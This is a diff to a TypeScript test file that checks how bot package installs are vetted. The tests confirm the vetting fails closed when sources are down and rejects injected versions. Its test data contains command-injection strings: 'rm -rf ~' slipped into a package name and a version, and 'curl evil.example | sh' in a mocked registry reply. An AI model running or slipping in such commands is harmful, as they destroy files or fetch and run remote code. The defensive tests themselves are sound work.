@@ -5,6 +5,7 @@ import {
   EquipmentService,
   installCommand,
   registryInstalls,
+  safeVersion,
   vetPackage,
 } from '../src/bots/equipment.ts';
 import type { BotComputers } from '../src/computer/computers.ts';
@@ -95,6 +96,48 @@ describe('what a bot may put on its own computer', () => {
     }) as typeof fetch;
     expect((await vetPackage('apt', 'ngspice', never, NOW)).ok).toBe(true);
     expect((await vetPackage('pip', 'x; rm -rf ~', never, NOW)).ok).toBe(false);
+  });
+
+  it('a source that cannot be reached is not a package that does not exist, and lets nothing through', async () => {
+    const down = (async () => {
+      throw new Error('getaddrinfo ENOTFOUND');
+    }) as typeof fetch;
+    for (const [manager, name] of [
+      ['pip', 'numpy'],
+      ['npm', 'left-pad'],
+      ['conda', 'pymol-open-source'],
+      ['git', 'thliebig/openEMS'],
+    ] as const) {
+      const v = await vetPackage(manager, name, down, NOW);
+      expect(v.ok, manager).toBe(false);
+      expect(v.reasons.join(), manager).toMatch(/could not be reached/);
+      expect(v.reasons.join(), manager).not.toMatch(/is not on|does not exist/);
+    }
+    // The registry answers, the vulnerability database does not: unchecked is not checked.
+    const noOsv = (async (input: string | URL | Request) =>
+      String(input).startsWith('https://api.osv.dev')
+        ? new Response('down', { status: 503 })
+        : registry({})(input)) as typeof fetch;
+    const v = await vetPackage('pip', 'scikit-rf', noOsv, NOW);
+    expect(v.ok).toBe(false);
+    expect(v.reasons.join()).toMatch(/vulnerability database could not be reached/);
+  });
+
+  it('never puts a version into a command that is not plainly a version', async () => {
+    expect(safeVersion('1.3.0')).toBe('1.3.0');
+    expect(safeVersion('2024.03.1+cu121')).toBe('2024.03.1+cu121');
+    expect(safeVersion("1.0'; rm -rf ~; '")).toBeNull();
+    expect(safeVersion(undefined)).toBeNull();
+    const evil = (async () =>
+      Response.json({
+        latest_version: "1.0'; curl evil.example | sh; '",
+        created_at: OLD,
+      })) as typeof fetch;
+    const v = await vetPackage('conda', 'pymol-open-source', evil, NOW);
+    expect(v.version).toBeNull();
+    expect(installCommand('conda', 'pymol-open-source', v.version)).toBe(
+      'conda install -y -c conda-forge pymol-open-source',
+    );
   });
 
   it('reads the PyPI and npm packages out of a shell command', () => {
